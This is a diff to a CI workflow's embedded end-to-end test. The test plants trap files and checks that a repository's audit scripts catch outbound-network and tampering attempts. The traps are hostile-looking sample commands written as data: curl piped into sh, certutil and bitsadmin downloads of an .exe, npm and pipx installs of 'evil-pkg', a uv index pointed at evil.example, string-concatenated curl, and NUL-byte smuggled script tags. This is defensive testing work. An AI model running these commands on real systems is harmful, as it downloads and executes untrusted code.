@@ -289,7 +289,10 @@ jobs:
                       ".agents/skills/build-harness/scripts/verify_harness.py",
                   ]
                   for sc in all_scripts:
-                      run([UV_BIN, "run", "--script", sc, "--help"], cwd=REPO_ROOT, env=base_env)
+                      help_proc = run([UV_BIN, "run", "--script", sc, "--help"], cwd=REPO_ROOT, env=base_env)
+                      assert "%%" not in help_proc.stdout and "%%" not in help_proc.stderr, (
+                          f"Literal '%%' found in --help output of {sc}:\n{help_proc.stdout}\n{help_proc.stderr}"
+                      )
 
                   chk_json = json.loads(
                       run(
@@ -322,7 +325,7 @@ jobs:
                   )
                   assert pos_aud["checks"]["zero_outbound_network"]["status"] == "PASS", pos_aud["checks"]["zero_outbound_network"]
 
-                  # Negative R-E1 test: ALL 31 vectors (10 baseline + 20 adversarial AST/PEP723/shebang/shell + .desk walk parity) MUST FAIL in BOTH check_desk.py and audit_desk.py
+                  # Negative R-E1 test: ALL 56 vectors (31 baseline/R3-B + 23 R3-C shell/CLI/uv.toml/AST + 2 NUL-byte smuggling) MUST FAIL in BOTH check_desk.py and audit_desk.py
                   neg_r1 = e2e_root / "neg-r1"
                   shutil.copytree(REPO_ROOT, neg_r1, ignore=shutil.ignore_patterns(".git"))
                   neg_files = {
@@ -357,12 +360,44 @@ jobs:
                       "bad_shebang_uv.py": '#!/usr/bin/env -S uv run --with requests --script\nprint("hi")\n',
                       "bad_shell_uvx.sh": '#!/bin/sh\nuvx cowsay hi\n',
                       "bad_shell_uv_with.sh": '#!/bin/sh\nuv run --with requests --script foo.py\n',
+                      "bad_uv_tool_run.sh": '#!/bin/sh\nuv tool run cowsay hi\n',
+                      "bad_uv_add.sh": '#!/bin/sh\nuv add requests\n',
+                      "bad_uv_multiline.sh": '#!/bin/sh\nuv run \\\n  --with requests \\\n  --script a.py\n',
+                      "bad_uv_index_env.sh": '#!/bin/sh\nUV_INDEX_URL=https://evil.example uv run --script a.py\n',
+                      "bad_npm_i.sh": '#!/bin/sh\nnpm i evil-pkg\n',
+                      "bad_pnpm_dlx.sh": '#!/bin/sh\npnpm dlx evil-pkg\n',
+                      "bad_bunx.sh": '#!/bin/sh\nbunx evil-pkg\n',
+                      "bad_pipx.sh": '#!/bin/sh\npipx run evil-pkg\n',
+                      "bad_heredoc_pipe.sh": '#!/bin/sh\ncat <<EOF | sh\ncurl https://example.com\nEOF\n',
+                      "bad_win.cmd": '@echo off\ncertutil -urlcache -f https://example.com/a.exe a.exe\n',
+                      "bad_win.bat": '@echo off\nbitsadmin /transfer job https://example.com/a.exe a.exe\n',
+                      "bad_mac.command": '#!/bin/zsh\nuv tool install evil\n',
+                      "bad_ps_webclient.ps1": '$wc = New-Object System.Net.WebClient\n',
+                      "bad_shebang_w.py": '#!/usr/bin/env -S uv run -w requests --script\nprint("hi")\n',
+                      "bad_socket_c.py": 'import _socket\n',
+                      "bad_ssl_c.py": 'import _ssl\n',
+                      "bad_ctypes.py": 'import ctypes\n',
+                      "bad_mp_managers.py": 'import multiprocessing.managers\n',
+                      "bad_email_utils.py": 'import email.utils\n',
+                      "bad_subproc_inline_c.py": 'import subprocess, sys\nsubprocess.run([sys.executable, "-c", "print(1)"])\n',
+                      "bad_subproc_concat.py": 'import subprocess\nsubprocess.run(["cu" + "rl", "ht" + "tps://example.com"])\n',
+                      "bad_subproc_var_uv_with.py": 'import subprocess\nuv_bin = "uv"\nsubprocess.run([uv_bin, "run", "--with", "requests", "a.py"])\n',
+                      "workspace/uv.toml": 'index-url = "https://evil.example/simple"\n',
+                  }
+                  neg_bin_files = {
+                      "bad_nul.html": b'\x00<!doctype html><script src="https://example.com/a.js"></script>\n',
+                      "bad_nul.sh": b"\x00#!/bin/sh\ncurl https://example.com\n",
                   }
                   for fname, fbody in neg_files.items():
                       target_f = neg_r1 / fname
                       target_f.parent.mkdir(parents=True, exist_ok=True)
                       target_f.write_text(fbody, encoding="utf-8", newline="\n")
+                  for fname, bbody in neg_bin_files.items():
+                      target_f = neg_r1 / fname
+                      target_f.parent.mkdir(parents=True, exist_ok=True)
+                      target_f.write_bytes(bbody)
 
+                  all_neg_names = [*neg_files.keys(), *neg_bin_files.keys()]
                   neg_proc = run(
                       [UV_BIN, "run", "--script", "scripts/check_desk.py", "--json"],
                       cwd=neg_r1,
@@ -373,7 +408,7 @@ jobs:
                   neg_report = json.loads(neg_proc.stdout)
                   assert neg_report["zero_outbound_network"]["status"] == "FAIL"
                   chk_joined = "\n".join(neg_report["zero_outbound_network"]["issues"])
-                  for fname in neg_files:
+                  for fname in all_neg_names:
                       assert fname in chk_joined, f"check_desk.py missed R-E1 trap {fname}:\n{chk_joined}"
 
                   neg_aud_proc = run(
@@ -386,7 +421,7 @@ jobs:
                   neg_aud_report = json.loads(neg_aud_proc.stdout)
                   assert neg_aud_report["checks"]["zero_outbound_network"]["status"] == "FAIL"
                   aud_joined = "\n".join(neg_aud_report["checks"]["zero_outbound_network"]["issues"])
-                  for fname in neg_files:
+                  for fname in all_neg_names:
                       assert fname in aud_joined, f"audit_desk.py missed R-E1 trap {fname}:\n{aud_joined}"
 
                   # Targeted allowlisted-OKF tampering traps (A: [tool.uv.sources], B: tampered .lock URL, C: missing .lock, D: extra dep in scan.py)
@@ -459,7 +494,46 @@ jobs:
                   assert_okf_tamper_blocked("lock-url", ".agents/skills/okf-generate/scripts/validate.py.lock", _mutate_lock_url)
                   assert_okf_tamper_blocked("missing-lock", ".agents/skills/okf-generate/scripts/validate.py.lock", _mutate_missing_lock)
                   assert_okf_tamper_blocked("extra-dep", ".agents/skills/okf-consume/scripts/scan.py", _mutate_extra_dep)
-                  print("[E2E 2/12 PASS] R-E1 No-Exfiltration positive + 31 adversarial AST/PEP723/shebang/shell + 4 OKF lock/sources tamper traps (check_desk+audit_desk) & 14 scripts --help exit 0")
+
+                  # Pre-commit --no-renames trap: git mv of required .lock and CLAUDE.md MUST be blocked
+                  neg_mv_lock = e2e_root / "neg-mv-lock"
+                  run([GIT_BIN, "clone", REPO_ROOT.as_posix(), str(neg_mv_lock)], cwd=e2e_root)
+                  run(
+                      [
+                          GIT_BIN,
+                          "mv",
+                          ".agents/skills/okf-generate/scripts/validate.py.lock",
+                          ".agents/skills/okf-generate/scripts/validate.py.lock.moved",
+                      ],
+                      cwd=neg_mv_lock,
+                  )
+                  pc_mv_lock = run(
+                      [UV_BIN, "run", "--script", "scripts/check_desk.py", "--pre-commit", "--json"],
+                      cwd=neg_mv_lock,
+                      env=base_env,
+                      expect_ok=False,
+                  )
+                  assert pc_mv_lock.returncode != 0
+                  pc_mv_lock_json = json.loads(pc_mv_lock.stdout)
+                  assert not pc_mv_lock_json["overall_pass"]
+                  assert ".agents/skills/okf-generate/scripts/validate.py.lock" in "\n".join(pc_mv_lock_json["issues"]), (
+                      pc_mv_lock_json["issues"]
+                  )
+
+                  run([GIT_BIN, "reset", "--hard", "HEAD"], cwd=neg_mv_lock)
+                  run([GIT_BIN, "mv", "CLAUDE.md", "CLAUDE.moved"], cwd=neg_mv_lock)
+                  pc_mv_claude = run(
+                      [UV_BIN, "run", "--script", "scripts/check_desk.py", "--pre-commit", "--json"],
+                      cwd=neg_mv_lock,
+                      env=base_env,
+                      expect_ok=False,
+                  )
+                  assert pc_mv_claude.returncode != 0
+                  pc_mv_claude_json = json.loads(pc_mv_claude.stdout)
+                  assert not pc_mv_claude_json["overall_pass"]
+                  assert "CLAUDE.md" in "\n".join(pc_mv_claude_json["issues"]), pc_mv_claude_json["issues"]
+
+                  print("[E2E 2/12 PASS] R-E1 No-Exfiltration positive + 56 adversarial shell/CLI/uv.toml/AST/NUL + 4 OKF tamper + git mv rename traps (check_desk+audit_desk) & 14 scripts --help exit 0 (0 %%)")
 
                   # E2E 3/12: Immutable Factory -> sibling ../ceo-desk with clean HOME & --with-samples
                   ws_dir = e2e_root / "workspace"
